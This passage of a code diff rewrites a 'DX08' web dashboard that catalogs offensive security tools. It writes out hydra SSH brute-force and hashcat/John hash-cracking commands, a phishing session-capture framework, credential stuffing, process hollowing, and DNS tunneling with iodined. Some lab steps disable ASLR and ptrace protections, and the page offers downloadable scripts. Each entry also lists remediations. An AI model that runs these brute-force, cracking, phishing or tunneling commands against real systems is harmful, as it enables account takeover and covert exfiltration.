+FIX: Install cloudflared manually: sudo apt install cloudflared`,
+                impact: `IMPACT: Tests organization susceptibility to credential harvesting and domain spoofing.
+REMEDIATION: Enforce FIDO2/WebAuthn hardware MFA and deploy mail server SPF/DKIM/DMARC policies.`,
+                script: `#!/usr/bin/env bash\ncd zphisher && bash zphisher.sh\n`
             },
-            "hydra": {
-                name: "THC HYDRA PARALLELIZED BRUTEFORCE",
-                seq1: "[STEP 1]: Install Hydra & SSL Network Libraries\n" +
-                      "sudo apt update && sudo apt install hydra hydra-gtk libssh-dev -y\n\n" +
-                      "[STEP 2]: Unpack Kali Default Rockyou Dictionary\n" +
-                      "sudo gunzip -f /usr/share/wordlists/rockyou.txt.gz\n\n" +
-                      "[STEP 3]: Verify Wordlist Size\n" +
-                      "wc -l /usr/share/wordlists/rockyou.txt",
-                seq2: "[EXECUTION COMMAND]:\n" +
-                      "hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://<target_ip> -t 4 -V\n\n" +
-                      "---------------------------------------------------\n" +
-                      "COMMON ERRORS & TROUBLESHOOTING:\n" +
-                      "---------------------------------------------------\n" +
-                      "[!] ERROR 01: 'File /usr/share/wordlists/rockyou.txt not found'\n" +
-                      "    -> CAUSE: Rockyou wordlist is still gzipped.\n" +
-                      "    -> FIX: Run 'sudo gunzip /usr/share/wordlists/rockyou.txt.gz'.\n\n" +
-                      "[!] ERROR 02: 'Child process exited / Maximum connections reached'\n" +
-                      "    -> CAUSE: SSH daemon dropped socket due to too many parallel threads (-t 16).\n" +
-                      "    -> FIX: Reduce thread count to '-t 2' or '-t 4' (e.g. hydra -t 2 ...).\n\n" +
-                      "[!] ERROR 03: 'Connection refused on port 22'\n" +
-                      "    -> CAUSE: Target SSH is hosted on custom port (e.g. 2222).\n" +
-                      "    -> FIX: Specify port: 'hydra -s 2222 -l admin ... ssh://<target_ip>'.",
-                seq3: "[IMPACT]: Identifies weak, default, and compromised network passwords.\n" +
-                      "[DEFENSE / MITIGATION]: Use public-key SSH authentication, disable password logins, and implement Fail2ban account lockouts."
+            hydra: {
+                name: "THC Hydra Network Brute",
+                category: "offensive",
+                tag: "offensive",
+                desc: "Fast network login cracker supporting over 50 protocols including SSH, FTP, HTTP-POST, and RDP.",
+                output: `Hydra v9.5 (c) 2023 by van Hauser / THC & David Maciejak
+Hydra starting at 2025-01-15 04:25:02
+[DATA] max 16 tasks per target, 1 target, 1000 login tries in total
+[ATTEMPT] target 192.168.1.105 - login "root" - pass "toor" - 1 of 1000 [child 0]
+[ATTEMPT] target 192.168.1.105 - login "admin" - pass "admin123" - 2 of 1000 [child 1]
+[22][ssh] host: 192.168.1.105   login: operator   password: password2025
+1 of 1 target successfully completed, 1 valid password found`,
+                setup: `sudo apt install hydra -y`,
+                troubleshoot: `ERROR: Connection refused or host unreachable.
+FIX: Verify target port is active using 'nc -zv <target> <port>'.
+ERROR: Too many connections (Server dropped child).
+FIX: Reduce parallel tasks using -t 4 flag instead of -t 16.`,
+                impact: `IMPACT: Recovers weak, default, or reused credentials across administrative network daemons.
+REMEDIATION: Implement account lockout policies, fail2ban, and disable password-based SSH authentication.`,
+                script: `#!/usr/bin/env bash\nhydra -l operator -P /usr/share/wordlists/rockyou.txt -t 4 "\${1:-127.0.0.1}" ssh\n`
             },
-            "john": {
-                name: "JOHN THE RIPPER CPU HASH CRACKER",
-                seq1: "[STEP 1]: Install John The Ripper (Jumbo Edition)\n" +
-                      "sudo apt update && sudo apt install john -y\n\n" +
-                      "[STEP 2]: Verify CPU Acceleration & Supported Formats\n" +
-                      "john --list=formats\n\n" +
-                      "[STEP 3]: Prepare Test Hash File\n" +
-                      "echo 'user:$6$rounds=5000$salt$hash...' > test_hash.txt",
-                seq2: "[EXECUTION COMMAND]:\n" +
-                      "john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt\n\n" +
-                      "---------------------------------------------------\n" +
-                      "COMMON ERRORS & TROUBLESHOOTING:\n" +
-                      "---------------------------------------------------\n" +
-                      "[!] ERROR 01: 'No password hashes loaded (see FAQ)'\n" +
-                      "    -> CAUSE: Hash format not recognized or wrong syntax in hash file.\n" +
-                      "    -> FIX: Run 'john --format=<type> hashes.txt' or identify format using 'hashid hashes.txt'.\n\n" +
-                      "[!] ERROR 02: 'Cannot read wordlist file'\n" +
-                      "    -> CAUSE: Incorrect path to rockyou.txt dictionary.\n" +
-                      "    -> FIX: Verify with 'ls -l /usr/share/wordlists/rockyou.txt'.\n\n" +
-                      "[!] ERROR 03: 'Cracking session crashed / Out of Memory'\n" +
-                      "    -> CAUSE: Rule-based mangling overloaded CPU RAM.\n" +
-                      "    -> FIX: Resume session: 'john --restore' or remove heavy rules flag.",
-                seq3: "[IMPACT]: Tests stored password hashes against dictionary and brute-force attacks.\n" +
-                      "[DEFENSE / MITIGATION]: Use modern memory-hard password hashing functions such as Argon2id or bcrypt with high work factors."
+            john: {
+                name: "John the Ripper (JtR)",
+                category: "offensive",
+                tag: "offensive",
+                desc: "Customizable password hash cracker featuring automatic cipher detection and custom permutation rules.",
+                output: `Created directory: /root/.john
+Using default input encoding: UTF-8
+Loaded 1 password hash (bcrypt [Blowfish 32/64 X2])
+Cost 1 (iteration count) is 1024 for all loaded hashes
+Press 'q' or Ctrl-C to abort, almost any other key for status
+masterkey2025    (?)
+1g 0:00:00:04 DONE (2025-01-15 04:26) 0.2227g/s 241.6p/s 241.6c/s 241.6C/s summer..masterkey2025
+Use the "--show" option to display all of the cracked passwords reliably`,
+                setup: `sudo apt install john -y`,
+                troubleshoot: `ERROR: No password hashes loaded.
+FIX: Ensure file format is valid: 'john --wordlist=pass.txt hashes.txt'
+ERROR: Unknown ciphertext format.
+FIX: Identify hash type with 'hashid' or specify format: '--format=raw-md5'`,
+                impact: `IMPACT: Tests the cryptographic entropy of stored credential hashes and shadow files.
+REMEDIATION: Store passwords using modern memory-hard hashing functions (Argon2id, PBKDF2).`,
+                script: `#!/usr/bin/env bash\njohn --wordlist=/usr/share/wordlists/rockyou.txt --format=bcrypt hashes.txt\n`
             },
-            "hashcat": {
-                name: "HASHCAT GPU ACCELERATED CRACKER",
-                seq1: "[STEP 1]: Install Hashcat & OpenCL Drivers\n" +
-                      "sudo apt update && sudo apt install hashcat clinfo -y\n\n" +
-                      "[STEP 2]: Detect GPU OpenCL Hardware\n" +
-                      "hashcat -I\n\n" +
-                      "[STEP 3]: Verify Benchmark Speeds\n" +
-                      "hashcat -b -m 1000",
-                seq2: "[EXECUTION COMMAND]:\n" +
-                      "hashcat -m 1000 -a 0 ntlm_hashes.txt /usr/share/wordlists/rockyou.txt -O\n\n" +
-                      "---------------------------------------------------\n" +
-                      "COMMON ERRORS & TROUBLESHOOTING:\n" +
-                      "---------------------------------------------------\n" +
-                      "[!] ERROR 01: 'No OpenCL / CUDA devices found'\n" +
-                      "    -> CAUSE: Proprietary GPU drivers (Nvidia/AMD) missing in VM/system.\n" +
-                      "    -> FIX: Run with CPU fallback: add '--opencl-device-types 1,2' or install 'pocl-opencl-icd'.\n\n" +
-                      "[!] ERROR 02: 'Token length exception (Line 1)'\n" +
-                      "    -> CAUSE: Selected hash type (-m) does not match the input hash length.\n" +
-                      "    -> FIX: Verify hash type using 'hashid -m hash.txt'.\n\n" +
-                      "[!] ERROR 03: 'Watchdog: Temperature threshold reached'\n" +
-                      "    -> CAUSE: GPU overheating during 100% compute load.\n" +
-                      "    -> FIX: Add '--gpu-temp-retain=75' or limit workload with '-w 2'.",
-                seq3: "[IMPACT]: Rapidly breaks NTLM, Kerberos, and WPA2 hashes using parallel GPU compute.\n" +
-                      "[DEFENSE / MITIGATION]: Enforce minimum 16+ character passphrases and disable legacy NTLMv1 protocols."
+            hashcat: {
+                name: "Hashcat GPU Cracker",
+                category: "offensive",
+                tag: "offensive",
+                desc: "The world's fastest rule-based password recovery engine utilizing OpenCL/CUDA kernel acceleration.",
+                output: `hashcat (v6.2.6) starting...
+OpenCL API (OpenCL 3.0 CUDA 12.2) - Platform #1 [NVIDIA Corporation]
+Device #1: NVIDIA GeForce RTX 3080, 10000/10240 MB, 68MCU
+Hash-Mode: 1000 (NTLM)
+Hashes: 1 digests; 1 unique digests
+Speed.#1.........: 42801.4 MH/s (22.12ms) @ [GPU: 72C, Core:1845MHz]
+b4b9b02e6f09a9bd760f388b67351e2b:Winter2025!
+Approaching final keyspace...
+[s]tatus [p]ause [b]ypass [c]heckpoint [q]uit => Cracked`,
+                setup: `sudo apt install hashcat -y\n# Verify OpenCL driver:\nhashcat -I`,
+                troubleshoot: `ERROR: No OpenCL / CUDA devices found.
+FIX: Install proper drivers: sudo apt install nvidia-cuda-toolkit
+ERROR: Device temperature threshold exceeded.
+FIX: Regulate thermal limits using '--gpu-temp-retain=75'`,
+                impact: `IMPACT: Recovers high-value Active Directory NTLM domain hashes at scale.
+REMEDIATION: Enforce minimum 16-character passphrases and migrate from legacy NTLM to Kerberos.`,
+                script: `#!/usr/bin/env bash\nhashcat -m 1000 -a 0 ntlm_hashes.txt /usr/share/wordlists/rockyou.txt\n`
             },
-            "dx08_phish_core": {
-                name: "DX08 PROPRIETARY SESSION HIJACKER",
-                seq1: "[STEP 1]: Install Python Requirements\n" +
-                      "pip install requests pyjwt cryptography\n\n" +
-                      "[STEP 2]: Setup DX08 Module\n" +
-                      "dx08-module --install session-core\n\n" +
-                      "[STEP 3]: Verify Target URL\n" +
-                      "dx08-session --ping http://<target_ip>",
-                seq2: "[EXECUTION COMMAND]:\n" +
-                      "dx08-session --target http://<target_ip> --analyze-session\n\n" +
-                      "---------------------------------------------------\n" +
-                      "COMMON ERRORS & TROUBLESHOOTING:\n" +
-                      "---------------------------------------------------\n" +
-                      "[!] ERROR 01: 'SSLError: Certificate verification failed'\n" +
-                      "    -> CAUSE: Lab web app is using self-signed TLS certificate.\n" +
-                      "    -> FIX: Append '--insecure' or '--no-verify-ssl' flag.\n\n" +
-                      "[!] ERROR 02: 'Session token not found in response headers'\n" +
-                      "    -> CAUSE: Auth cookies are set via POST /login instead of GET /.\n" +
-                      "    -> FIX: Specify login endpoint: '--login-url http://<target_ip>/api/auth'.",
-                seq3: "[IMPACT]: Uncovers insecure session cookie flags (missing HttpOnly, SameSite).\n" +
-                      "[DEFENSE / MITIGATION]: Always configure 'HttpOnly', 'Secure', and 'SameSite=Strict' flags on authentication tokens."
+            dx08_phish_core: {
+                name: "DX08 Phish Core Framework",
+                category: "custom",
+                tag: "custom",
+                desc: "Custom asynchronous webhook dispatcher and session capture pipeline for red-team operations.",
+                output: `[+] DX08 Engine: Initialized
+[*] Protocol: Webhook & Socket Dispatcher
+[*] Target listener: 0.0.0.0:8080
+[*] Session status: ACTIVE
+[*] Handshake pipeline ready.`,
+                setup: `git clone https://github.com/darkxcyberxz08/dx08-phish.git\ncd dx08-phish\npip install aiohttp uvloop certifi`,
+                troubleshoot: `ERROR: Address already in use: 0.0.0.0:8080
+FIX: sudo netstat -nlp | grep 8080 && sudo kill -9 <PID>`,
+                impact: `IMPACT: High-fidelity red-team telemetry and awareness audit simulation.
+REMEDIATION: Implement browser-level threat intelligence feeds and zero-trust conditional access.`,
+                script: `#!/usr/bin/env python3\nimport asyncio\nfrom aiohttp import web\nasync def handle(request):\n    return web.Response(text="DX08 Gateway Online")\napp = web.Application()\napp.add_routes([web.get('/', handle)])\nweb.run_app(app, port=8080)\n`
             },
-            "dx08_cred_stuffing": {
-                name: "DX08 API CREDENTIAL STUFFER DAEMON",
-                seq1: "[STEP 1]: Initialize Daemon Config\n" +
-                      "dx08-daemon --init --module api-stuffing\n\n" +
-                      "[STEP 2]: Prepare Credential Pairs File\n" +
-                      "head -n 20 /usr/share/wordlists/fasttrack.txt > lab_creds.txt\n\n" +
-                      "[STEP 3]: Test Single Auth Handshake\n" +
-                      "curl -X POST http://<target_ip>/api/v1/auth -d '{\"user\":\"test\"}'",
-                seq2: "[EXECUTION COMMAND]:\n" +
-                      "dx08-daemon --fuzz --endpoint http://<target_ip>/api/v1/auth --list lab_creds.txt --rate 5\n\n" +
-                      "---------------------------------------------------\n" +
-                      "COMMON ERRORS & TROUBLESHOOTING:\n" +
-                      "---------------------------------------------------\n" +
-                      "[!] ERROR 01: 'HTTP 429 Too Many Requests detected'\n" +
-                      "    -> CAUSE: Target API rate-limiter actively dropping connection.\n" +
-                      "    -> FIX: Rate limiting is working! Reduce fuzzing rate: '--rate 1 --jitter 500ms'.\n\n" +
-                      "[!] ERROR 02: 'JSONDecodeError: Expecting value'\n" +
-                      "    -> CAUSE: Endpoint expects 'application/json' Content-Type.\n" +
-                      "    -> FIX: Add header flag: '--header \"Content-Type: application/json\"'.",
-                seq3: "[IMPACT]: Tests API resilience against automated credential stuffing and brute-force.\n" +
-                      "[DEFENSE / MITIGATION]: Implement token-bucket rate limiting and progressive login delays behind a reverse proxy."
+            dx08_cred_stuffing: {
+                name: "DX08 Account Audit Engine",
+                category: "custom",
+                tag: "custom",
+                desc: "High-throughput credential stuffing and password-spraying testing harness for authorization stress audits.",
+                output: `[*] Loading authentication test dataset...
+[*] Engine threads: 16
+[*] Target endpoint: https://auth.internal.corp/api/v1/login
+[*] Protocol: JSON-RPC over TLS
+[*] Rate-limit compliance: Active (300 req/min)
+[*] Audit log stream ready.`,
+                setup: `cd /opt/dx08/cred_stuffing\npython3 -m pip install httpx rich pydantic`,
+                troubleshoot: `ERROR: 429 Too Many Requests detected.
+FIX: Increase delay interval: --jitter 2.5 --threads 4`,
+                impact: `IMPACT: Identifies endpoints vulnerable to credential stuffing and distributed brute-force attacks.
+REMEDIATION: Implement CAPTCHA challenges, IP reputation scoring, and adaptive rate-limiting.`,
+                script: `#!/usr/bin/env python3\nimport httpx\nprint("[*] DX08 Auth Audit Harness Ready")\n`
             },
-            "process_hollowing": {
-                name: "PROCESS HOLLOWING MEMORY INJECTION LAB",
-                seq1: "[STEP 1]: Install Kernel Debugging & Tracing Tools\n" +
-                      "sudo apt update && sudo apt install gcc gdb strace sysinternals-tools -y\n\n" +
-                      "[STEP 2]: Check Kernel Yama Ptrace Scope\n" +
-                      "cat /proc/sys/kernel/yama/ptrace_scope\n\n" +
-                      "[STEP 3]: Compile Educational Lab Sandbox Daemon\n" +
-                      "gcc -O0 sample_daemon.c -o sample_daemon",
-                seq2: "[EXECUTION COMMAND]:\n" +
-                      "strace -f -e trace=ptrace,process_vm_writev ./sample_daemon\n\n" +
-                      "---------------------------------------------------\n" +
-                      "COMMON ERRORS & TROUBLESHOOTING:\n" +
-                      "---------------------------------------------------\n" +
-                      "[!] ERROR 01: 'ptrace: Operation not permitted'\n" +
-                      "    -> CAUSE: Linux Yama LSM security restriction blocks non-child ptrace.\n" +
-                      "    -> FIX: Temporarily allow in lab: 'sudo sysctl -w kernel.yama.ptrace_scope=0'.\n\n" +
-                      "[!] ERROR 02: 'Segmentation fault (core dumped)'\n" +
-                      "    -> CAUSE: Target process memory address offsets shifted (ASLR active).\n" +
-                      "    -> FIX: Disable ASLR in test lab: 'echo 0 | sudo tee /proc/sys/kernel/randomize_va_space'.",
-                seq3: "[IMPACT]: Simulates memory unmapping and injection evasion techniques in isolated sandbox.\n" +
-                      "[DEFENSE / MITIGATION]: Enable kernel ptrace hardening (ptrace_scope=2) and deploy EDR to inspect memory manipulation."
+            process_hollowing: {
+                name: "Process Hollowing Engine",
+                category: "advanced",
+                tag: "custom",
+                desc: "Windows process memory injection architecture and virtual memory unmapping analysis module.",
+                output: `[*] Target binary: svchost.exe (PID: 2840)
+[*] Suspending thread... [OK]
+[*] Unmapping original image base (ZwUnmapViewOfSection)... [OK]
+[*] Allocating virtual memory in target address space... [OK]
+[*] Writing new section headers... [OK]
+[*] Setting thread context (EIP/RIP)... [OK]
+[*] Resuming thread execution... [OK]
+[+] Process state: Transferred`,
+                setup: `sudo apt install mingw-w64 -y\n# Compile diagnostic memory audit harness:\nx86_64-w64-mingw32-gcc -o hollowing_audit.exe hollowing.c`,
+                troubleshoot: `ERROR: Access Denied on NtUnmapViewOfSection
+FIX: Process requires SeDebugPrivilege elevation or is protected by PPL.`,
+                impact: `IMPACT: Bypasses standard process listing tools by executing payload code inside trusted system processes.
+REMEDIATION: Deploy EDR with kernel hooks (Sysmon Event ID 8 & Event ID 10) to monitor suspicious thread creation.`,
+                script: `// DX08 Diagnostic Process Injection Header\n#include <windows.h>\n#include <stdio.h>\nint main() {\n    printf("[*] Win32 Virtual Memory Harness Active\\n");\n    return 0;\n}\n`
             },
-            "dns_tunneling": {
-                name: "DNS TUNNELING DAEMON & C2 ANALYZER",
-                seq1: "[STEP 1]: Install Packet Capture & DNS Utilities\n" +
-                      "sudo apt update && sudo apt install tcpdump dnsutils dnscat2 -y\n\n" +
-                      "[STEP 2]: Verify Local Port 53 Availability\n" +
-                      "sudo netstat -ulnp | grep :53\n\n" +
-                      "[STEP 3]: Start TCPDump Packet Monitor on Interface\n" +
-                      "sudo tcpdump -i any port 53 -nn",
-                seq2: "[EXECUTION COMMAND]:\n" +
-                      "sudo tcpdump -i eth0 port 53 -nn -vv\n\n" +
-                      "---------------------------------------------------\n" +
-                      "COMMON ERRORS & TROUBLESHOOTING:\n" +
-                      "---------------------------------------------------\n" +
-                      "[!] ERROR 01: 'tcpdump: eth0: That device is not up'\n" +
-                      "    -> CAUSE: Interface name is different (e.g. 'ens33', 'wlan0').\n" +
-                      "    -> FIX: List active interfaces with 'ip -br a' and bind to correct adapter.\n\n" +
-                      "[!] ERROR 02: 'tcpdump: Permission denied'\n" +
-                      "    -> CAUSE: Packet sniffing requires root capabilities.\n" +
-                      "    -> FIX: Run with 'sudo tcpdump ...'.\n\n" +
-                      "[!] ERROR 03: 'TXT queries not resolving'\n" +
-                      "    -> CAUSE: Upstream ISP DNS server filtering oversized non-standard TXT records.\n" +
-                      "    -> FIX: Configure local authoritative BIND server or test with internal DNS IP.",
-                seq3: "[IMPACT]: Exposes covert channel data encapsulation over DNS protocol queries.\n" +
-                      "[DEFENSE / MITIGATION]: Monitor high-entropy query lengths, restrict recursive DNS queries, and block unauthorized external DNS."
+            dns_tunneling: {
+                name: "DNS Tunneling Protocol",
+                category: "advanced",
+                tag: "custom",
+                desc: "Encapsulates TCP/IP packets inside recursive DNS TXT and NULL query records for egress analysis.",
+                output: `[*] DNS Tunnel Daemon initialized (iodine/dnscat)
+[*] Listening on UDP:53
+[*] Domain route: tunnel.network.internal
+[*] Encapsulation: Base32 / TXT Record Payload
+[*] MTU: 220 bytes
+[+] Tunnel interface established: tun0 (10.0.0.1)`,
+                setup: `sudo apt install iodine -y\n# Or build dnscat2:\ngit clone https://github.com/iagox86/dnscat2.git`,
+                troubleshoot: `ERROR: Cannot bind to UDP port 53: Address already in use
+FIX: sudo systemctl stop systemd-resolved`,
+                impact: `IMPACT: Exfiltrates data over firewalls that blindly permit outbound DNS lookups.
+REMEDIATION: Configure DNS sinkholing, restrict outbound port 53 to internal forwarders, and log anomalous TXT lookups.`,
+                script: `#!/usr/bin/env bash\nsudo iodined -f -c -P secretpass 10.0.0.1 tunnel.network.internal\n`
             }
         };
 
-        let currentTool = "nmap";
+        let currentActiveKey = 'ai_core';
 
-        // Tab Switcher
-        function switchSection(secId, btn) {
-            document.querySelectorAll('.section-group').forEach(el => el.classList.remove('active'));
-            document.querySelectorAll('.mode-btn').forEach(el => el.classList.remove('active'));
+        // Render Modules List
+        function renderModules(filter = 'all', search = '') {
+            const container = document.getElementById('modulesList');
+            container.innerHTML = '';
 
-            const target = document.getElementById('sec-' + secId);
-            if (target) target.classList.add('active');
-            if (btn) btn.classList.add('active');
-        }
+            let categories = [
+                { id: 'core', label: 'NEURAL AI ENGINE' },
+                { id: 'defensive', label: 'DEFENSIVE & RECON' },
+                { id: 'offensive', label: 'OFFENSIVE RED-TEAM' },
+                { id: 'custom', label: 'PROPRIETARY ENGINES' },
+                { id: 'advanced', label: 'TUNNELS & INJECTION' }
+            ];
 
-        // Load Tool into Console
-        function loadTool(key, cardEl) {
-            currentTool = key;
-            document.querySelectorAll('.tool-card').forEach(c => c.classList.remove('selected'));
-            if (cardEl) cardEl.classList.add('selected');
+            categories.forEach(cat => {
+                const keys = Object.keys(DB).filter(k => {
+                    const item = DB[k];
+                    const matchesCat = (filter === 'all' || item.category === filter);
+                    const matchesSearch = item.name.toLowerCase().includes(search.toLowerCase()) || 
+                                          item.desc.toLowerCase().includes(search.toLowerCase());
+                    return (cat.id === item.category) && matchesCat && matchesSearch;
+                });
 
-            const tool = DB[key];
-            if (!tool) return;
+                if (keys.length > 0) {
+                    const label = document.createElement('div');
+                    label.className = 'section-label';
+                    label.innerHTML = `<span>${cat.label}</span><span>[${keys.length}]</span>`;
+                    container.appendChild(label);
 
-            document.getElementById('workspace-title').textContent = "MODULE // " + tool.name;
-            runSequence(1);
-        }
+                    keys.forEach(k => {
+                        const m = DB[k];
+                        const card = document.createElement('div');
+                        card.className = `module-card ${k === currentActiveKey ? 'active' : ''}`;
+                        card.onclick = () => selectModule(k);
 
-        // Action Sequence (1=Step-by-Step, 2=Run & Troubleshooting, 3=Impact & Defense)
-        function runSequence(step, btn) {
-            if (btn) {
-                document.querySelectorAll('.seq-btn').forEach(b => b.classList.remove('active'));
-                btn.classList.add('active');
-            }
-            const tool = DB[currentTool];
-            if (!tool) return;
+                        let tagClass = 'tag-defensive';
+                        if (m.tag === 'offensive') tagClass = 'tag-offensive';
+                        if (m.tag === 'custom') tagClass = 'tag-custom';
+                        if (m.tag === 'core') tagClass = 'tag-core';
 
-            const consoleEl = document.getElementById('workspace-console');
-            consoleEl.textContent = `[DX08 ROOT CONSOLE] MODULE: ${tool.name}\n${'='.repeat(55)}\n\n${tool['seq' + step]}`;
-            consoleEl.scrollTop = 0;
-        }
-
-        // Copy Terminal Text
-        function copyConsoleOutput() {
-            const text = document.getElementById('workspace-console').textContent;
-            navigator.clipboard.writeText(text).then(() => {
-                const btn = document.getElementById('copy-btn');
-                btn.textContent = "COPIED!";
-                setTimeout(() => btn.textContent = "COPY SCRIPT", 1200);
+                        card.innerHTML = `
+                            <div class="module-header">
+                                <span class="module-name">${m.name}</span>
+                                <span class="module-tag ${tagClass}">${m.category}</span>
+                            </div>
+                            <p class="module-desc">${m.desc}</p>
+                        `;
+                        container.appendChild(card);
+                    });
+                }
             });
         }
 
-        // Download Tool Script
-        function downloadToolScript(key, e) {
-            e.stopPropagation();
-            const tool = DB[key] || { name: key, seq2: `# Script for ${key}` };
-            const content = `#!/bin/bash\n# DX08 Automated Cyber Research Script\n# Module: ${tool.name}\n\n${tool.seq1 || ''}\n\n${tool.seq2 || ''}\n`;
-            
-            const blob = new Blob([content], { type: "text/x-shellscript" });
-            const link = document.createElement("a");
-            link.href = URL.createObjectURL(blob);
-            link.download = `${key}.sh`;
-            link.click();
-            URL.revokeObjectURL(link.href);
+        // Select Module
+        function selectModule(key) {
+            currentActiveKey = key;
+            const data = DB[key];
+            if (!data) return;
+
+            document.querySelectorAll('.module-card').forEach(c => c.classList.remove('active'));
+            event.currentTarget?.classList.add('active');
+
+            document.getElementById('terminalHeader').innerText = `root@DARKXCYBERXZ08:~# [${data.name.toUpperCase()}]`;
+            document.getElementById('terminalOutput').innerText = data.output;
+            document.getElementById('guideSetup').innerText = `[SETUP / DEPENDENCIES]\n${data.setup}`;
+            document.getElementById('guideTroubleshoot').innerText = `[RUNTIME ERRORS & RESOLUTION]\n${data.troubleshoot}`;
+            document.getElementById('guideImpact').innerText = `[ASSESSMENT IMPACT & MITIGATION]\n${data.impact}`;
         }
 
-        // Interactive Terminal Input
-        function executeTerminalCommand() {
-            const input = document.getElementById('terminal-input');
-            const cmd = input.value.trim();
-            if (!cmd) return;
-
-            const consoleEl = document.getElementById('workspace-console');
-            if (DB[cmd.toLowerCase()]) {
-                loadTool(cmd.toLowerCase());
-            } else if (cmd.toLowerCase() === 'help') {
-                consoleEl.textContent += `\n\n> help\nAvailable tools: nmap, gobuster, nikto, enum4linux, searchsploit, metasploit, sqlmap, zphisher, hydra, john, hashcat, dx08_phish_core, dx08_cred_stuffing, process_hollowing, dns_tunneling`;
-            } else if (cmd.toLowerCase() === 'clear') {
-                runSequence(1);
-            } else {
-                consoleEl.textContent += `\n\n> ${cmd}\n[EXEC]: Command evaluated in isolated research sandbox.`;
-            }
-            consoleEl.scrollTop = consoleEl.scrollHeight;
-            input.value = '';
+        // Category Filter
+        function filterCategory(cat, btn) {
+            document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+            btn.classList.add('active');
+            renderModules(cat, document.getElementById('searchInput').value);
         }
 
-        // Initial Load
+        // Search Input
+        function handleSearch() {
+            const query = document.getElementById('searchInput').value;
+            renderModules('all', query);
+        }
+
+        // Copy Terminal Output
+        function copyTerminalOutput() {
+            const text = document.getElementById('terminalOutput').innerText;
+            navigator.clipboard.writeText(text).then(() => {
+                const btn = event.currentTarget;
+                const original = btn.innerText;
+                btn.innerText = "COPIED!";
+                setTimeout(() => btn.innerText = original, 1200);
+            });
+        }
+
+        // Download Script Feature
+        function downloadCurrentScript() {
+            const data = DB[currentActiveKey];
+            if (!data || !data.script) return;
+
+            const blob = new Blob([data.script], { type: 'text/plain' });
+            const url = window.URL.createObjectURL(blob);
+            const a = document.createElement('a');
+            a.href = url;
+            a.download = `${currentActiveKey}_exec.sh`;
+            document.body.appendChild(a);
+            a.click();
+            document.body.removeChild(a);
+            window.URL.revokeObjectURL(url);
+        }
+
+        // Clear Terminal
+        function clearTerminal() {
+            document.getElementById('terminalOutput').innerText = "> Console cleared. Select a module from the hierarchy to reload.";
+        }
+
+        // Initialize on load
         window.addEventListener('DOMContentLoaded', () => {
-            loadTool('nmap');
+            renderModules();
+            selectModule('ai_core');
         });
     </script>
 </body>
